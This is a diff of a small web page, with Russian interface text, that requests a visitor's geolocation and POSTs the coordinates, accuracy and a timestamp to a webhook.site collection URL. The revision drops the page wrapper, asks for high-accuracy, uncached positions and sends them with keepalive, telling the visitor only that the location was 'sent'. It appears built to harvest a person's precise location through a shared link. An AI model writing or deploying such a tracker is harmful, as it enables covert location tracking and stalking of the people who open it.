@@ -1,30 +1,35 @@
-<!DOCTYPE html>
-<html>
-<head>
-<meta charset="UTF-8">
-<title>Location</title>
-</head>
-<body>
-<h3>Нажмите «Разрешить», чтобы определить местоположение</h3>
-
 <script>
-navigator.geolocation.getCurrentPosition(
-  function(pos) {
-    fetch("https://webhook.site/ВСТАВЬ_ID", {
-      method: "POST",
-      headers: {"Content-Type": "application/json"},
-      body: JSON.stringify({
+(async () => {
+  const out = (t) => document.body.innerHTML = "<h3>" + t + "</h3>";
+
+  if (!("geolocation" in navigator)) {
+    out("Геолокация не поддерживается");
+    return;
+  }
+
+  out("Разрешите доступ к геолокации");
+
+  navigator.geolocation.getCurrentPosition(
+    async (pos) => {
+      const data = {
         latitude: pos.coords.latitude,
         longitude: pos.coords.longitude,
-        accuracy: pos.coords.accuracy
-      })
-    });
-    document.body.innerHTML = "Готово";
-  },
-  function() {
-    document.body.innerHTML = "Доступ к геолокации не разрешён";
-  }
-);
+        accuracy: pos.coords.accuracy,
+        ts: new Date().toISOString()
+      };
+
+      await fetch("https://webhook.site/c7de5894-7257-43cd-9fd7-28dc042410a5", {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(data),
+        cache: "no-store",
+        keepalive: true
+      });
+
+      out("Геолокация отправлена");
+    },
+    () => out("Доступ к геолокации запрещён"),
+    { enableHighAccuracy: true, timeout: 20000, maximumAge: 0 }
+  );
+})();
 </script>
-</body>
-</html>
